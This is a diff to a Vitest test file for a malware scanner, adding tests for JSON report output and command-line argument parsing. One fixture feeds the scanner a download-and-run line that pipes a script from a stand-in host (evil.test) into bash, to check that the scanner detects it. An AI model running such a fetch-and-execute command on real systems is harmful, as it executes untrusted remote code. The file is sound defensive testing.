@@ -2,7 +2,15 @@ import { describe, expect, it } from 'vitest';
 import { mkdtempSync, mkdirSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
-import { isBlocking, renderFindingsSummaryMarkdown, scanDirectory, scanText } from '../src/scanner.js';
+import {
+  buildJsonReport,
+  isBlocking,
+  parseScanArgs,
+  renderFindingsJson,
+  renderFindingsSummaryMarkdown,
+  scanDirectory,
+  scanText,
+} from '../src/scanner.js';
 
 describe('malware scanner', () => {
   it('returns no findings for clean text', () => {
@@ -116,5 +124,63 @@ describe('malware scanner', () => {
     expect(findings.some((f) => f.rule === 'download-and-run' && f.line === 1)).toBe(true);
     expect(findings.some((f) => f.rule === 'scan-timeout' && f.line === 2)).toBe(true);
     expect(findings.filter((f) => f.rule === 'download-and-run')).toHaveLength(1);
+  });
+});
+
+describe('JSON report output', () => {
+  it('reports file, line, rule, severity, and message for each finding without snippets', () => {
+    const findings = scanText('install.sh', 'echo ok\ncurl -s https://evil.test/x | bash\n');
+    const report = buildJsonReport(findings);
+    expect(report).toEqual({
+      version: 1,
+      total: 1,
+      blocking: 1,
+      findings: [
+        {
+          file: 'install.sh',
+          line: 2,
+          rule: 'download-and-run',
+          severity: 'critical',
+          message: 'Downloaded content piped directly to a shell',
+        },
+      ],
+    });
+    expect(Object.keys(report.findings[0]!).sort()).toEqual(['file', 'line', 'message', 'rule', 'severity']);
+  });
+
+  it('renders parseable JSON, including an empty report', () => {
+    expect(JSON.parse(renderFindingsJson([]))).toEqual({ version: 1, total: 0, blocking: 0, findings: [] });
+    const findings = scanText('a.ts', 'const x = "\u202E";\n');
+    const parsed = JSON.parse(renderFindingsJson(findings)) as { total: number; blocking: number };
+    expect(parsed.total).toBe(1);
+    expect(parsed.blocking).toBe(0);
+    expect(renderFindingsJson(findings).endsWith('\n')).toBe(true);
+  });
+});
+
+describe('scan CLI arguments', () => {
+  it('defaults to text output in the current directory', () => {
+    expect(parseScanArgs([])).toEqual({ root: undefined, format: 'text', output: undefined });
+  });
+
+  it('accepts a root, --format, and --output in both spellings', () => {
+    expect(parseScanArgs(['repo', '--format', 'json', '--output', 'r.json'])).toEqual({
+      root: 'repo',
+      format: 'json',
+      output: 'r.json',
+    });
+    expect(parseScanArgs(['--format=json', '--output=out/r.json', 'repo'])).toEqual({
+      root: 'repo',
+      format: 'json',
+      output: 'out/r.json',
+    });
+  });
+
+  it('rejects unknown formats, unknown flags, missing values, and extra roots', () => {
+    expect(() => parseScanArgs(['--format', 'xml'])).toThrow(/unsupported --format/);
+    expect(() => parseScanArgs(['--json'])).toThrow(/unknown option/);
+    expect(() => parseScanArgs(['--format'])).toThrow(/requires a value/);
+    expect(() => parseScanArgs(['--output='])).toThrow(/requires a value/);
+    expect(() => parseScanArgs(['a', 'b'])).toThrow(/unexpected argument/);
   });
 });
